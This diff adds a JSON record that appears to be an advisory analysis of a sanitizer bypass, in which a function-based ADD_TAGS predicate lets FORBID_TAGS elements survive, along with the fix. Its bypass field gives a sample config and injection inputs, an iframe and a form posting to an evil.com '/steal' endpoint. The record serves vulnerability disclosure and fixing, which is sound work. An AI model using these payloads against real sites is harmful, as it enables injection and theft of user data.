@@ -1,0 +1,11 @@
+{
+  "id": "GHSA-h7mw-gpvr-xq4m",
+  "summary": "The first patch made FORBID_ATTR take priority over a function-based ADD_ATTR predicate, and it stopped function predicates from carrying over between calls. It did not give FORBID_TAGS the same priority over a function-based ADD_TAGS predicate. The second patch adds that check.",
+  "bypass_reasons": [
+    {
+      "check": "src/purify.ts, _sanitizeElements: the \"Remove element if anything forbids its presence\" condition. FORBID_TAGS[tagName] is only checked inside the second operand, `(!ALLOWED_TAGS[tagName] || FORBID_TAGS[tagName])`, after `!(EXTRA_ELEMENT_HANDLING.tagCheck instanceof Function && EXTRA_ELEMENT_HANDLING.tagCheck(tagName))`. When the ADD_TAGS predicate returns true, the first operand is false and the && short-circuits, so FORBID_TAGS is never checked. The first patch added an early FORBID_ATTR return to _isValidAttribute but no matching FORBID_TAGS check here.",
+      "bypass": "Call sanitize with a config that has a function ADD_TAGS that returns true for the tag (e.g. ADD_TAGS: tag => true) and also FORBID_TAGS: ['iframe'] (or 'form', 'object', 'embed'). Input such as '<iframe src=\"https://evil.com\"></iframe>' or '<form action=\"https://evil.com/steal\">…</form>' skips the removal branch. The forbidden element stays in the output, and its src/action/data attributes pass normal attribute checks because they are allowed http(s) URLs. The result is iframe, object, embed or form injection even though the caller forbade those tags.",
+      "fixed_by": "src/purify.ts, _sanitizeElements: the second patch changes the removal condition to `FORBID_TAGS[tagName] || (!(tagCheck instanceof Function && tagCheck(tagName)) && !ALLOWED_TAGS[tagName])`. FORBID_TAGS is now checked first and always sends the element to the removal branch, whatever the ADD_TAGS predicate returns. This matches the FORBID_ATTR early return from the first patch."
+    }
+  ]
+}
